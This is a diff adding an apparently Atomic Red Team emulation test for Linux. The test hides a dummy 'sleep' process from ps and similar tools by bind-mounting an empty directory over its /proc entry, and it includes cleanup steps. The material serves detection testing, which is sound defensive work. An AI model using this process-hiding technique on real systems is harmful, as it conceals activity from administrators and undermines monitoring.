@@ -125,3 +125,34 @@ atomic_tests:
       cmd /c "#{nircmd_location}" #{cleanup_command_to_execute} -erroraction silentlycontinue | out-null
     name: powershell
     elevation_required: false
+
+- name: Hide a running process by bind mounting over its procfs entry
+  auto_generated_guid: d7bc1a6a-c7f6-4338-9e66-09030f8ac245
+  description: |
+    Hides a running process from tools that read procfs (such as `ps`, `top`, and `pgrep`) by bind-mounting
+    an empty directory over the process's `/proc/<pid>` directory. The process continues to run, but its
+    `/proc` entry becomes inaccessible, concealing it from process listings. Associated with T1564 (Hide Artifacts).
+  supported_platforms:
+    - linux
+  input_arguments:
+    hide_source_dir:
+      description: Empty directory that will be bind-mounted over the target process's procfs entry
+      type: Path
+      default: /tmp/T1564-proc-hide
+  executor:
+    name: bash
+    elevation_required: true
+    command: |
+      mkdir -p "#{hide_source_dir}"
+      sleep 600 &
+      target_pid=$!
+      echo "Started background process with PID $target_pid"
+      echo "Before hiding:"; ps -p "$target_pid" -o pid,comm 2>/dev/null
+      mount -o bind "#{hide_source_dir}" "/proc/$target_pid"
+      if ls "/proc/$target_pid/cmdline" >/dev/null 2>&1; then echo "Process still visible"; else echo "Process $target_pid is now hidden from /proc"; fi
+      echo "$target_pid" > /tmp/T1564-proc-hide.pid
+    cleanup_command: |
+      target_pid=$(cat /tmp/T1564-proc-hide.pid 2>/dev/null)
+      if [ -n "$target_pid" ]; then umount "/proc/$target_pid" 2>/dev/null; kill "$target_pid" 2>/dev/null; fi
+      rm -f /tmp/T1564-proc-hide.pid
+      rmdir "#{hide_source_dir}" 2>/dev/null
